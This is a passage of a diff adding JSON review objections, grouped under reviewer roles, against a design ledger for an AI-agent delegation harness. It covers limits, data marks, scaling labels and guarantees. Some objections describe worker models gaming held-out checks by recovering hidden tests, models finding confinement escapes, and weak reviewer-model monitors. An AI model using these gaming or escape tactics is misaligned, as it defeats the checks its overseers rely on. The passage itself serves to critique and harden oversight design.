+    "objection": "Under df13's voiding rule, a falsified premise turns each label citing it into FALLS (observed) if the falsifier showed the class falling, and otherwise the label 'stays LINEAR'. ds14 is labelled FALLS, derived from pm16 (what one program run does rises with competence). In a stall world, pm16's falsifier holds: work per program run stays flat. ds14's class then neither falls (so it can't be FALLS observed) nor was ever LINEAR, so 'stays LINEAR' is undefined for it. Relabelling it LINEAR would claim it may raise M, which nothing supports. The rule only works for labels that started as LINEAR or SUPERLINEAR.",
+    "counterexample": "In 2027, pm16's falsifier holds: on the fixed task set, files changed and network requests per program run are flat across generations. The rule's two branches give ds14 either FALLS (observed), which the falsifier doesn't show, or 'stays LINEAR', which it never was. The right label, CONSTANT (one count bounds a constant share), isn't reachable.",
+    "repair": "Rewrite the voiding rule: 'a falsified premise voids the labels naming it; each becomes FALLS (observed) if the falsifier showed the class falling, CONSTANT (observed) if it showed the class flat, else LINEAR as an upper bound.'"
+   },
+   {
+    "ids": [
+     "pm18",
+     "ds3",
+     "sr137",
+     "sr143"
+    ],
+    "kind": "hidden-premise",
+    "severity": "medium",
+    "objection": "pm18 joins a trend claim, (a) 'proofs get cheaper across generations', with a level claim, (b) 'accepting a law costs less attention than reading the code or its tests'. ds3 offers law checks 'because proofs get easier', and under sr137/sr143 the falsifier holding withdraws that offer. If models stall, (a) is falsified even if (b) holds at today's level for principals who read the law's language. Law checks would then be dropped from ds3's offer although they still save attention. The design rests on the trend when it only needs the level.",
+    "counterexample": "In 2027, no new generation raises the share of proven changes under 500 lines, so (a) holds and sr143 triggers sr137. Yet for a team that reads Lean, accepting a 40-line law for a parser is measured at 10 minutes, against 60 minutes reviewing the parser and its tests. ds3 stops offering law checks to exactly the principals they help.",
+    "repair": "Split pm18 into pm18a (level: for principals who read the law's language, accepting a law costs less attention than accepting the work, at an equal inadequate-acceptance rate) and pm18b (trend: the proof-found share rises). ds3 cites pm18a for offering law checks. sr137 triggers only when pm18a's falsifier holds, and pm18b affects only the scaling label."
+   },
+   {
+    "ids": [
+     "pm12",
+     "pm1",
+     "tm2",
+     "tm5",
+     "tm7",
+     "tm10"
+    ],
+    "kind": "hidden-premise",
+    "severity": "medium",
+    "objection": "pm12 lists pm1 as a dependency and is stated 'along the scope principals delegate per generation (pm1)'. In a stall world, pm1 is falsified (its falsifier (a) or (b)), and pm12 then has no defined path to be measured along. Its falsifier ('while competence rises') can't be tested either. Yet tm2, tm5, tm7 and tm10 all rest their non-FALLS argument on 'pm12 keeps it from falling'. The structural classes clearly still matter when progress stalls, but the ledger has no premise saying they persist at a fixed scope.",
+    "counterexample": "From 2026 to 2028, c doesn't rise (sr104: untested), so pm1(a) is falsified. pm12's 'scope per generation' is undefined, and its falsifier ('while competence rises') can never fire. tm10's scaling argument then cites a premise that is neither true nor false, even though crash incidents per contract are measurably constant.",
+    "repair": "Remove pm1 from pm12's dependencies. Restate pm12 as: 'at a fixed scope, and along whatever scope principals delegate, incidents of the four classes per accepted contract do not fall as competence changes.' Add a falsifier that works at fixed competence: incidents per contract fall at a fixed generation over time, with infrastructure failure rates factored out."
+   },
+   {
+    "ids": [
+     "ds12"
+    ],
+    "kind": "unsupported-design",
+    "severity": "medium",
+    "objection": "ds12 routes every typed objection (goal wrong, ambiguous, impossible, harmful) only into the record and summary, 'not as a question'. So the principal first sees it at report time, after the run has spent its limits on the reading the agent itself flagged as doubtful. This is only cheap if objections are rare or agents usually resolve ambiguity correctly, which is a competence bet. At today's level, objections of kind 'impossible' or 'ambiguous' are frequent and often right, and the design turns each one into a wasted full run plus a q decision.",
+    "counterexample": "An autoresearch run gets the goal 'reach 95% on the eval'. At iteration 3 the agent objects that the target is impossible: the label noise ceiling is 91%. The objection sits in the record. The loop runs to its limit of 200 iterations and $40. The principal reads the objection in the report and amends the goal. With a demand under tm6, the run would have parked or been redirected at iteration 3.",
+    "repair": "Let an objection of kind 'impossible', 'ambiguous' or 'harmful' be raised as a demand within the attention allowance (tm6), with the safe default 'continue' when its window closes. It still amends nothing. The other kinds stay as recorded assertions."
+   },
+   {
+    "ids": [
+     "sr48",
+     "sr80",
+     "df8",
+     "ds3"
+    ],
+    "kind": "unsupported-design",
+    "severity": "medium",
+    "objection": "Under sr48, a flag from a named reviewer model on any run qualifies the label, turning 'verified' into 'checks passed' (sr80). There is no precision bar. This only stays useful if reviewer false-positive rates fall with progress. At today's level a reviewer that flags many honest runs makes 'checks passed' the norm: 'verified' stops carrying signal, and every flagged run costs an acceptance follow-up (a1). That works against tm3's scaling argument, which relies on a1 going down. It never makes the label overclaim, but it can make the guarantee-backed label worthless in practice.",
+    "counterexample": "A reviewer model with a measured 25% false-flag rate on honest runs is named in sr48. A quarter of runs whose command checks all pass ship as 'checks passed (process flagged)'. Principals open each one to read the flag, which raises a1 above a0 for that class.",
+    "repair": "A reviewer flag qualifies the label only if the reviewer's precision for the run's pairing (sr96), measured on seeded honest and gaming runs, is at least a registered bound. Otherwise the flag is reported as an assertion with its count, and the label is unchanged."
+   },
+   {
+    "ids": [
+     "bet",
+     "tm12",
+     "sr104",
+     "pm13"
+    ],
+    "kind": "missing-statement",
+    "severity": "medium",
+    "objection": "In a stall world, the bet's outcome is 'untested' (sr104: c did not rise). Its falsifier only covers pairs whose competence rose, and a saturated measure is never read as 'c did not rise' (sr114). The ledger then has no statement saying what follows for Eukhe's worth or design priorities. The LINEAR labels 'stand as upper bounds' forever, the scaling apparatus can't be decided, and nothing says the case for Eukhe then rests on pm13 (M > 1 at one generation) alone. Without that, readers in 2029 can't tell whether design choices made for the scaling story (law-check emphasis, ds14's FALLS-driven confinement urgency) still have support.",
+    "counterexample": "On 2028-12-31, generations G1 and G2 differ by less than the registered competence margin, so the outcome is 'untested'. Measured M is 1.4 on both. The ledger states no conclusion: the bet is neither won nor lost, and no statement says a constant M of 1.4 is the claim Eukhe then stands on.",
+    "repair": "Add an AXIOM or THEOREM: 'If competence does not rise (bet untested), Eukhe's claim is pm13 at the current generation: M > 1, published per account. Scaling labels are reported as untested, and no design is retained only on a LINEAR or SUPERLINEAR argument without a measured level benefit.'"
+   }
+  ]
+ },
+ "mathematician": {
+  "objections": [
+   {
+    "ids": [
+     "tm2",
+     "tm9",
+     "tm5",
+     "tm4",
+     "tm6"
+    ],
+    "kind": "invalid-inference",
+    "severity": "high",
+    "objection": "Several THEOREMs state conclusions that do not follow from their listed deps. They follow only from spec rows (sr*) or from definitions that defer to spec rows. This breaks the rule that a THEOREM is derivable from its deps alone. It also reverses the stated order, in which specs follow the philosophy.",
+    "counterexample": "tm2 concludes 'Holds are released only on sr148's paths' and 'spend or end time passes a limit only on sr131's paths'. No dep lists release or overrun paths, so a ledger that dropped sr131 or added a sixth path would contradict tm2 while keeping every dep. tm9 step 4 claims an acceptance is a decision 'ending the snapshot (df12)', but df12 says only that the snapshot is 'kept per sr32 and sr97'; acceptance ending it comes from sr102. tm5's 'within carved shares none starves' cites sr35/sr71/sr149, and no dep says anything about scheduling within a share.",
+    "repair": "Split each such theorem in two. The derivable part stays a THEOREM, for example 'a limit is never exceeded by a ruled effect'. The enumerated paths and mechanisms become DESIGN statements linked to sr131, sr148 and sr102. Alternatively, raise the needed facts into the ledger as DEFINITIONs or AXIOMs and list them as deps."
+   },
+   {
+    "ids": [
+     "tm5",
+     "tm10"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "tm5 says without condition that no message between agents is duplicated. tm10 says at-most-once holds per recorded effect, not per intent, and that an agent's resubmission is a new effect that is not deduplicated against the interrupted one (sr141 gives it a new id). The sr34 inbox deduplicates by effect id, so a resubmitted message gets through.",
+    "counterexample": "Agent A sends message m as effect e1. The core crashes after the start record is written, and e1 is reported interrupted. A's model resubmits m, and the core rules it as e2 with a new id. The core then relaunches e1 under va6, because the inbox is authoritative, and delivers it. Target B receives m twice, under e1 and e2. tm5 is false.",
+    "repair": "Weaken tm5 to: 'No message effect is delivered twice; a resubmission is a new message, reported paired with the interrupted one where digests match (sr141).'"
+   },
+   {
+    "ids": [
+     "ds2",
+     "va4",
+     "tm11",
+     "df5"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "va4(1) is never traded: the principal bounds where data goes. The shipped interactive default (ds2 realising sr120) grants the configured provider the highest mark. That grant does not come from the principal. It overrides marks the principal set on the principal channel, and df5's default mark of 'private' does not limit it.",
+    "counterexample": "The principal marks a credentials file 'secret' on the principal channel and starts an interactive run with no standing profile. The agent reads the file, and tm11 marks its output secret. The next model request sends it to the provider, which the shipped default allows at the highest mark. Secret data leaves under a grant the principal never made, while va4(1) promises the principal bounds where data goes.",
+    "repair": "Cap the shipped default provider grant at the default mark (private). Sending data marked above that needs a grant set on the principal channel. Otherwise, add to va4(1) that filled defaults may widen data flow, and state that on the report's first line."
+   },
+   {
+    "ids": [
+     "df3",
+     "df6",
+     "va6"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "Interface declarations get conflicting status. df3 lists 'the interface declarations of the tools, providers and targets' as contract terms, then says 'An operator's declaration is not a term'. df6 puts 'tools' reports and declarations' in the trusted base without condition, and sr128 says 'tools' declared contracts are trusted'. va6 says a declaration made by a generic tool never makes a relaunch safe.",
+    "counterexample": "A generic MCP tool declares 'deduplicates by key'. Under df6 that declaration is trusted, so a relaunch is safe. Under va6 it does not count, so the effect stays interrupted. Separately, a target operator's deduplication declaration is a contract term under df3's list and not a term under df3's next sentence. These readings disagree on whether the relaunch is allowed.",
+    "repair": "In df6, write 'declarations admitted per va6 and sr126 (by the principal or the target's operator)'. In df3, say that the contract records the admitted declarations by digest, and that a declaration admitted from an operator is recorded beside the terms, not as one of them."
+   },
+   {
+    "ids": [
+     "tm8"
+    ],
+    "kind": "contradiction",
+    "severity": "medium",
+    "objection": "Exception (i) needs an unobserved declaration 'set on the principal channel'. df3 separates terms filled under va8 from terms set on the principal channel. So a write under a filled declaration fails (i) and is counted as irreversible. The later clause then exempts it from the allowance. sr100 says such writes are 'not counted as irreversible'. The text supports both classifications at once.",
+    "counterexample": "An interactive run uses the shipped 'project scope unobserved' declaration (sr73). The agent writes a file in scope. Reading 1, tm8(i): the write is irreversible, because the declaration was not set on the principal channel, yet it draws on no allowance. Reading 2, sr100: the write is not irreversible. The report's irreversible count differs between the two readings.",
+    "repair": "Change (i) to 'a term set on the principal channel or filled under va8', and keep the filled case marked as outside the guarantee. Alternatively, call such writes irreversible but exempt from the allowance, and fix sr100 to match."
+   },
+   {
+    "ids": [
+     "tm12",
+     "pm13"
+    ],
+    "kind": "missing-spec",
+    "severity": "medium",
+    "objection": "The term '(1 - rho) S_G' uses a scalar rho, but the ledger defines only per-class rho_k and the sum 'rho S_G'. The condition 'M > 1 exactly when ...' also assumes D1 > 0, which is never stated. M = D0/D1 is undefined when D1 = 0.",
+    "counterexample": "There are two readings. Reading A treats it as S_G minus the sum of rho_k S_G,k, which is what step 3 needs. Reading B treats rho as a mean of the rho_k, and an unweighted mean gives a different threshold. Take rho_1 = 0, rho_2 = 0.9, S_G,1 = 1 and S_G,2 = 9. Reading A gives 1.9. Reading B, with mean 0.45, gives 5.5. For an h + a1 - a0 between those values, the sign of M - 1 depends on the reading. Also, if q = R = a1 = h = S_N = 0 and every rho_k S_G,k = 0, then D1 = 0 and M is undefined.",
+    "repair": "Write 'S_G - rho S_G' or 'sum over k of (1 - rho_k) S_G,k', and add the assumption D1 > 0."
+   },
+   {
+    "ids": [
+     "va1",
+     "pm1",
+     "tm12",
+     "pm16"
+    ],
+    "kind": "missing-statement",
+    "severity": "medium",
+    "objection": "'Work' and 'scope' are never defined. Yet va1 says delegation's worth is accepted work per unit of attention. tm12 fixes W as equal across arms, pm1 says scope grows, and pm1(b)'s falsifier tests whether 'median work per accepted contract stays flat'. Without a unit, pm1(b) cannot be falsified, and 'W equal in both arms' cannot be checked.",
+    "counterexample": "One auditor measures work in lines changed and finds it rose. Another measures it in tasks completed at fixed difficulty and finds it flat. Both readings fit pm1(b), so its falsifier both holds and fails.",
+    "repair": "Add a DEFINITION. Work of an accepted contract: its size on a registered measure (for example task length at fixed success on df11's scale, registered per sr52). Scope delegated: the distribution of that measure over accepted contracts. pm1, tm12 and va1 then cite it."
+   },
+   {
+    "ids": [
+     "va8",
+     "df5",
+     "ds2"
+    ],
+    "kind": "contradiction",
+    "severity": "medium",
+    "objection": "va8 fills 'every time or count bound the contract fixes, sr160', and sr160 says such bounds are 'never unlimited or zero by omission'. df5 defines an allowance as a counted cap. But df5 says the shipped default may set allowances, the irreversible one included, to zero. sr51 gives non-interactive runs no irreversible allowance, and sr112's shipped default is zero.",
+    "counterexample": "A scheduled run sets no irreversible count. Is that count a 'count bound the contract fixes'? If it is, va8/sr160 forbid filling it with zero, yet ds2/sr51 do exactly that. If it is not, va8 never says which counts are exempt.",
+    "repair": "In va8, limit the never-zero rule to limits and to the time and count bounds sr160 lists, and state that allowances may be filled with zero."
+   },
+   {
+    "ids": [
+     "df13",
+     "tm4",
+     "tm5",
+     "tm11"
+    ],
+    "kind": "scaling-label",
+    "severity": "medium",
+    "objection": "df13 defines LINEAR as 'may raise M, but no premise derives that factor's growth; an upper bound'. That says nothing about a linear rate, so the label equivocates with its name. Statements whose own arguments say the class 'may fall' also carry it (tm4, tm5, tm11). So LINEAR covers rising, flat and falling effects at once, and it overlaps with CONSTANT.",
+    "counterexample": "tm4's argument says 'this class may fall; upper bound'. Reading A takes LINEAR as an effect on M that grows in proportion to competence, which contradicts 'may fall'. Reading B takes it as an unknown trend capped at not more than a premise-backed rise, which tells it apart from neither CONSTANT nor FALLS(unproven). A reader can't tell what tm4's label predicts for 2028.",
+    "repair": "Rename LINEAR to UNDERIVED (or BOUNDED-ABOVE), defined as 'no premise fixes the sign of the trend; it does not exceed SUPERLINEAR'. Also require each such label to say whether falling is possible."
+   }
+  ]
+ },
+ "scaling": {
+  "objections": [
+   {
+    "ids": [
+     "ds14",
+     "pm16"
+    ],
+    "kind": "scaling-label",
+    "severity": "high",
+    "objection": "ds14's FALLS argument mixes up 'work per program run' (what pm16 measures) with 'irreversible consequences one count bounds'. It also leaves out an opposite effect. The count is an allowance measured in program runs. If each program run does more, a contract needs fewer of them. Then the shipped count (sr100) runs out less often, so there are fewer parks and top-ups (h) per contract, and M rises. pm16 only says the label's 'of' quantity falls. It does not say ds14's net effect on M falls, and df13 labels by effect on M.",
+    "counterexample": "Same contract scope (pm1), interactive shipped default with a program-run count of 50. Generation N needs 60 program runs: it parks at 50, the principal tops up (+1 h). Generation N+1 does the same work in 20 runs, each touching more files (pm16 holds): no park, no top-up, h falls. Each run's outside reach is still unbounded and reported (sr54), so the share bounded per run was ~0 in both generations. The only thing that changed is h, and it moved M up. The FALLS argument does not survive this.",
+    "repair": "Split ds14's scaling. (a) Share of a program run's outside consequences one count bounds: FALLS by pm16 only if pm16 is sharpened to 'outside-scope sends and processes per program run rise'. (b) Effect on M through h from count exhaustion: LINEAR, no premise orders it. Overall label: LINEAR, upper bound, until a premise orders (a) against (b)."
+   },
+   {
+    "ids": [
+     "ds12",
+     "px2"
+    ],
+    "kind": "contradiction",
+    "severity": "medium",
+    "objection": "ds12 is labelled CONSTANT because 'recording is the same at every level'. But df13 labels a statement by its effect on M, not by whether its rule is invariant. px2 lists agents' objections (ds12) as a practice whose benefit is LINEAR. So the same feature carries two incompatible labels. Objections are counted with references in the summary (sr03), and the principal acts on them. That changes a1 and q, and both depend on competence.",
+    "counterexample": "A more capable model correctly raises 'goal ambiguous' on 30% of contracts instead of 5%. Each one prompts an amendment decision, but saves a rejected attempt that would otherwise count toward the accepted contract (sr61). D1 changes with competence, so ds12's effect on M is not independent of competence.",
+    "repair": "Either restrict ds12's 'of' to 'the recording guarantee, which by itself adds no decision', with argument 'its effect on M is px2's', or relabel ds12 LINEAR with px2's argument. Do not keep CONSTANT on the feature as a whole."
+   },
+   {
+    "ids": [
+     "ds10",
+     "tm7",
+     "tm11",
+     "ds6"
+    ],
+    "kind": "missing-statement",
+    "severity": "medium",
+    "objection": "ds10's argument says its value 'falls as escapes are found; no premise orders the two'. That reads the trend backwards. Under df9 a disclosed, unfixed escape voids confinement, so the guarantees resting on it (tm7's re-confinement, tm11's join for confined runs) stop holding. sr41 says red-teaming uses the strongest available model, and agents themselves become more capable, so escape discovery plausibly rises with competence. The ledger has no premise on escape discovery against fix latency. Without one, the labels that depend on confinement have no argument either way.",
+    "counterexample": "From 2027, each frontier generation finds a new escape in the listed OS mechanism within weeks, and the fix takes 60 days (sr41 time to fix). For most program runs a disclosed, unfixed escape is on the list in force. Confinement is rarely in force, and tm7, tm11 and ds10 fall back to the unconfined branch. The value of the confinement-dependent guarantees falls, which is FALLS (observed), not LINEAR.",
+    "repair": "Add a PREMISE: 'The rate at which escapes in listed mechanisms are disclosed, relative to the time to fix them, rises with competence', with a falsifier on sr41 data. Label ds10, and the confinement-conditioned parts of tm7 and tm11, FALLS by that premise, or LINEAR once its falsifier holds. Fix ds10's argument wording so it says which direction disclosure moves the value."
+   },
+   {
+    "ids": [
+     "ds2",
+     "pm16",
+     "sr60",
+     "sr42"
+    ],
+    "kind": "scaling-label",
+    "severity": "medium",
+    "objection": "ds2's LINEAR argument concedes that top-ups of filled values count in h and 'may rise'. But pm16 is a premise in this ledger that delivers the rise: at a fixed price table, a run commits spend faster as competence rises. Shipped defaults are fixed per release, and a run keeps its version (sr42). So a filled limit is reached sooner per contract, h rises, and M falls. df13 then requires FALLS. sr60's review is a spec row, not a premise, and its cadence follows releases, not model generations.",
+    "counterexample": "Release R ships a $5 default. A new generation arrives mid-cycle and spends 2x per run-hour on the same contract scope. Contracts that finished under $5 now hit it and need a /budget add decision. h per contract rises until release R+1 adjusts the default, and runs started earlier keep R's default.",
+    "repair": "Relabel ds2 FALLS (by pm16), or state the condition: CONSTANT/LINEAR only if a premise says default review keeps pace with each generation. Promote sr60's intent to a PREMISE with a falsifier (the top-up rate per contract does not rise across generations)."
+   },
+   {
+    "ids": [
+     "px2",
+     "pm14"
+    ],
+    "kind": "scaling-label",
+    "severity": "medium",
+    "objection": "px2 gives one LINEAR label to a bundle that contains a component whose fall a premise delivers: elicitation, by pm14. Under df13, a premise-delivered decrease is FALLS. Bundling it with features that have no stated trend hides the falling term inside an upper-bound label. It also blocks the voiding rule, because the elicitation part falls even if the others hold.",
+    "counterexample": "pm14 holds (the share of errors elicitation removes falls 2026-2028), and context management's benefit stays flat. px2's measured benefit to q falls overall, yet the label still reads LINEAR.",
+    "repair": "Split px2's scaling: elicitation and per-model argument repair FALLS (pm14); context management, routing, retries and objections LINEAR, upper bound."
+   },
+   {
+    "ids": [
+     "tm4",
+     "ds3",
+     "sr75"
+    ],
+    "kind": "missing-statement",
+    "severity": "medium",
+    "objection": "tm4's LINEAR argument rests only on pm3 giving no per-contract level. It ignores how much a held-out check protects as a function of the worker's competence. The lifetime allowance of 1-bit returns per check digest is fixed, while a more capable worker extracts more about the hidden content from each bit (adaptive overfitting). The measured share of gaming that held-out checks refute, which is the only part tm12 moves into S_G, can fall with competence. The ledger has no premise either way.",
+    "counterexample": "Allowance of 20 returns per digest. Generation N uses them at random and learns nothing. Generation N+1 runs a planned search over its submissions and recovers enough of the hidden tests to pass them by special-casing. The measured refuted share drops from 0.6 to 0.2, and tm4's contribution to M falls.",
+    "repair": "Add a PREMISE (or measured property) on the refuted share of held-out checks under a fixed return allowance across generations. Split tm4's scaling: held-out part FALLS if that premise holds, else LINEAR; ordinary checks LINEAR."
+   },
+   {
+    "ids": [
+     "ds3",
+     "pm18",
+     "tm12"
+    ],
+    "kind": "scaling-label",
+    "severity": "medium",
+    "objection": "ds3's 'of' names only gaming incidents in S_G. Yet the reason it cites pm18 is acceptance cost, which is the a1 term of tm12. pm18 is a premise saying law-checked acceptance gets cheaper as models improve, which lowers a1. The label never says why that does not make ds3 SUPERLINEAR. The reason is that pm18 states a level ('costs less than reading the work'), not that the gap grows with scope, so da1/da0 < 1/M is not delivered.",
+    "counterexample": "Reading 1: a1 falls by pm18 while a0 grows with scope (pm1), so M rises with competence, which is a SUPERLINEAR candidate. Reading 2: law size grows with scope at the same rate as the code, so da1/da0 is roughly a1/a0, and M rises only while that ratio is below 1/M. The label as written cannot tell these two readings apart.",
+    "repair": "Add a1 to ds3's 'of'. State: 'pm18 lowers a1 at each generation but no premise makes da1/da0 < 1/M across generations; LINEAR, upper bound.'"
+   },
+   {
+    "ids": [
+     "tm9"
+    ],
+    "kind": "scaling-label",
+    "severity": "low",
+    "objection": "tm9's 'of' includes 'acceptance attention'. tm12 says M counts decisions, not attention (sr52). So a scaling class claimed over attention is not a class of the statement's effect on M, which is what df13 defines. Under one reading the record helps attention but not M. Under the other it lowers a1 counted acts. The label does not say which.",
+    "counterexample": "The record shortens the time each acceptance takes from 30 to 10 minutes, but the number of acceptance acts stays 1. M is unchanged, and the label claimed a LINEAR rise in M on that ground.",
+    "repair": "Restrict tm9's 'of' to rho per class (decisions per incident) and a1 counted acts. Move attention to ds13's published-apart measures."
+   },
+   {
+    "ids": [
+     "ds13",
+     "sr37",
+     "sr69"
+    ],
+    "kind": "scaling-label",
+    "severity": "low",
+    "objection": "ds13's CONSTANT argument ('needed at every level') claims necessity, not independence of its effect on M. The capped-exposure unguarded arm (sr37, sr69) runs principals' contracts without guarantees and adds unbounded-incident decisions to their accounts. Those decisions scale with the S_G classes that pm12 says do not fall, at the scope pm1 grows.",
+    "counterexample": "A principal in the randomised capped-production arm (sr122) meets 3 unbounded overspend incidents per contract at generation N+1's larger scope, against 2 at N. ds13's measurement costs grow with scope, so its effect on account-level decisions is not independent of competence.",
+    "repair": "State that the arm's decisions are excluded from the principal's M and published apart. Then keep CONSTANT with the argument 'adds no decision counted in M'. Otherwise label it LINEAR."
+   }
+  ]
+ },
+ "formal": {
+  "objections": [
+   {
+    "ids": [
+     "tm12",
+     "tm3"
+    ],
+    "kind": "invalid-inference",
+    "severity": "high",
+    "objection": "tm12 step 4 gets the acceptance coefficients right (da0 → D1, da1 → −D0), but the rule it draws from them, 'acceptance terms raise it only while da1/da0 < 1/M', only holds if da0 > 0. Dividing D1·da0 − D0·da1 > 0 by da0 flips the inequality when da0 < 0. That is the expected 2028 case, where more capable output makes unguarded acceptance cheaper. tm3's LINEAR argument repeats the faulty rule.",
+    "counterexample": "Take D0 = 10, D1 = 5, so M = 2. Let da0 = −1 and da1 = −2: acceptance gets cheaper in both arms, more so with the report. Then D1·da0 − D0·da1 = −5 + 20 = 15 > 0, so M rises. But da1/da0 = 2, which is not < 1/M = 0.5. The theorem says M cannot rise here, and it does.",
+    "repair": "Restate as: 'acceptance terms raise M iff D1·da0 > D0·da1, that is, da1 < da0/M (for any sign of da0)'. Apply the same correction to tm3's scaling argument."
+   },
+   {
+    "ids": [
+     "tm5",
+     "tm2"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "tm5 says an indefinite park awaiting the principal holds 'only its run reserves'. tm2 says holds are released only on sr148's paths, and those cannot release the hold of a launched, unsettled effect (sr44, sr05, sr89 keep such holds). tm5's derivation never handles in-flight holds, so the clause contradicts tm2, which is in tm5's own deps.",
+    "counterexample": "A run launches a provider request whose outcome becomes unknown after a crash. No usage report and no authoritative answer arrives. It then parks awaiting the principal, with time declared unlimited. Under sr44, its worst-case hold on the account ledger stays reserved indefinitely, beyond its run reserves, and keeps room from other roots (pm9).",
+    "repair": "Change to 'holding only its run reserves and the holds of launched, unsettled effects, each listed (tm2, sr05)'. Add tm5 step 5's use of tm2's release paths."
+   },
+   {
+    "ids": [
+     "tm5",
+     "tm10"
+    ],
+    "kind": "overclaim",
+    "severity": "medium",
+    "objection": "Step 3 ('A message launches at most once (tm9, tm10)') only gives at-most-once per recorded effect. tm10 itself says an agent's resubmission is a new effect, not deduplicated. So 'No message between agents is duplicated' does not follow; what follows is per-effect-id uniqueness.",
+    "counterexample": "Agent A sends message m to child B. The core crashes after the start is written, and m is reported interrupted. A's model sees this and resends m, which gets a new effect id (sr141). The inbox deduplicates by effect id (sr34), so it delivers both. B receives m twice.",
+    "repair": "Sharpen to 'No message effect is delivered twice; an agent's resubmission is a new message, paired in the report as a possible duplicate (sr141)'."
+   },
+   {
+    "ids": [
+     "tm2"
+    ],
+    "kind": "hidden-premise",
+    "severity": "medium",
+    "objection": "tm2 claims spend passes a limit 'only on sr131's paths' and holds are released 'only on sr148's paths'. Exclusive claims like these need a premise that the lists are complete, and no ledger dep supplies one. Step 6 only says that overruns outside rulings get reported. The theorem rests on spec rows, which reverses the order philosophy → spec.",
+    "counterexample": "Here is an overrun path sr131 does not list. A provider retries server-side after a timeout and bills twice. The usage report covers one request; the invoice shows two. This is usage above the declared maximum only if the double billing counts as one effect's usage, and the deps cannot decide that.",
+    "repair": "Weaken to: 'spend passing a limit outside rulings is reported as an overrun or possible overrun (df2, df8, va3); the known paths are listed in sr131'. Alternatively, add a premise that sr131 is complete relative to the trusted base."
+   },
+   {
+    "ids": [
+     "tm2"
+    ],
+    "kind": "hidden-premise",
+    "severity": "medium",
+    "objection": "Step 4 ('an undeclared worst case may be unbounded (va5)') cites va5, which covers model outputs only. Whether a tool's or provider's spend is bounded depends on the provider, not the model, so it needs a premise about providers and tools that the ledger lacks. Step 1 has the same kind of gap: 'the principal answers (va1): risk is fixed first' goes from responsibility to an ex-ante cap without a premise that answering requires knowing the at-risk amount in advance.",
+    "counterexample": "A tool whose cost is fixed by construction (a flat-rate local call) but which declares no worst case is refused, and nothing in the deps justifies that. Conversely, if model output can't influence a provider's price, va5 gives no reason to treat its cost as unbounded.",
+    "repair": "Add a PREMISE: 'an effect's metered cost at a target can exceed any bound not declared in its interface declaration, and agent-chosen arguments can drive it there'. Add a value statement, or extend va1, to say the principal's answering requires a bound fixed before the risk is run."
+   },
+   {
+    "ids": [
+     "tm8"
+    ],
+    "kind": "hidden-premise",
+    "severity": "medium",
+    "objection": "Step 2 says a snapshot undoes a write only if 'no outside process acted, which a filled declaration does not show (va3)'. A declaration the principal sets doesn't show that either. It is a contract declaration, not a trusted-base part (df6), and not something the harness witnesses. Exception (i) therefore assumes the principal's observation declaration is true, and no dep says so. The asymmetry between set and filled declarations doesn't follow.",
+    "counterexample": "The principal sets 'scope unobserved until acceptance', but an IDE cloud-sync daemon they forgot about uploads every saved file. An agent writes a credential into the scope. The write is ruled reversible, so it draws on no allowance, and the sync then publishes the credential. Logically the filled default is no different.",
+    "repair": "Add to tm8's deps a premise that guarantees are relative to contract declarations, as tm9 states (breach = defect of a declaration). Apply it to set and filled declarations alike, keeping only the reporting difference. Alternatively, put the principal's observation declaration on the df6 list."
+   },
+   {
+    "ids": [
+     "tm4"
+    ],
+    "kind": "hidden-premise",
+    "severity": "medium",
+    "objection": "Step 4 ('Each return leaks a bit and a digest recurs across runs (tm3): a lifetime bound') has two gaps. That a return leaks at most a bit comes from sr12, not from any dep. And tm3 only says judgings are counted across runs, not that leaked information builds up and never goes stale. The jump from a per-run bound to a lifetime bound needs a premise that information leaked about a fixed check accumulates across periods.",
+    "counterexample": "Suppose information from a return becomes useless once a run ends, for example because the worker keeps no memory across runs. Then a per-run allowance would bound disclosure just as well, and the deps can't choose 'lifetime' over 'per run'. If instead the return's duration and spend leak more than one bit, the stated count bound fails.",
+    "repair": "Add a PREMISE: 'what a check's returns disclose accumulates across runs and accounts sharing an agent's memory or a provider's state, and each return discloses at most its verdict bit plus duration and spend'. Cite it in step 4."
+   },
+   {
+    "ids": [
+     "tm7"
+    ],
+    "kind": "hidden-premise",
+    "severity": "medium",
+    "objection": "Step 2 supports refusing new effects after a stop (the core checks at each ruling). Nothing in the deps supports 'the core ends the subtree's agents within a bound'. A time bound needs the harness clock (df6, sr33) and a premise that the operating system ends a tracked process in bounded time. pm8 (pauses) and the trusted-base OS bound are not cited.",
+    "counterexample": "An agent process is stuck in uninterruptible I/O on a hung network filesystem. The kill signal sits pending indefinitely. The core is live and no supervisor detects any loss, so the 'otherwise incomplete' branch never triggers. The theorem says the agent was ended within the bound, but it wasn't.",
+    "repair": "Add df6's OS/clock bound and pm8 to the deps, and say that a process not ended within the bound is listed as an incomplete stop (sr47), whether or not the core is live."
+   },
+   {
+    "ids": [
+     "pm12"
+    ],
+    "kind": "invalid-inference",
+    "severity": "medium",
+    "objection": "pm12 lists deps pm1 and pm8, but those support only the crash/provider class. Contention needs pm9. Overspend needs pm16 (commitment rate rises) or pm2. Overreach (submitting outside a grant) has no support at all, and could plausibly fall as models get better at following grants. tm2, tm5, tm7 and tm10 all argue LINEAR with 'pm12 keeps it from falling', so their labels rest on an unsupported class. A separate finding: no ledger statement is labelled SUPERLINEAR, and the bet has nothing that yields a rise, so no premise delivers a rise in M.",
+    "counterexample": "From 2026 to 2028, models trained on harness denials learn to stay inside their grants, so overreach per contract halves while crashes stay flat. pm12's falsifier fires for overreach only. Even so, under df13's voiding rule tm7's LINEAR argument, and ds6 which cites tm7, become FALLS (observed), because they rested on a class pm1 and pm8 never supported.",
+    "repair": "Split pm12 into one premise per class with its own falsifier. Give contention pm9 as a dep and overspend pm16, and either support overreach with a premise or drop it from pm12. tm7's scaling argument then cites only the overreach premise."
+   }
+  ]
+ },
+ "lawyer": {
+  "objections": [
+   {
+    "ids": [
+     "va1",
+     "va2",
+     "va8",
+     "ds2",
+     "sr120",
+     "sr73",
+     "sr51"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "va1 makes the principal answer for everything a run does, and va2 calls every term the principal's, filled terms included. But va8 and ds2 fill unset terms from shipped defaults that the operator chose and the principal never saw. Two examples: sr120 grants the configured provider the highest mark by default, and sr73 admits unconfined program runs by default. The record labels these terms 'shipped default, not set by the principal'. That label is itself evidence that the operator made the choice, while va1 puts the liability on the principal. Nothing in the ledger says who answers for a filled term, or from when.",
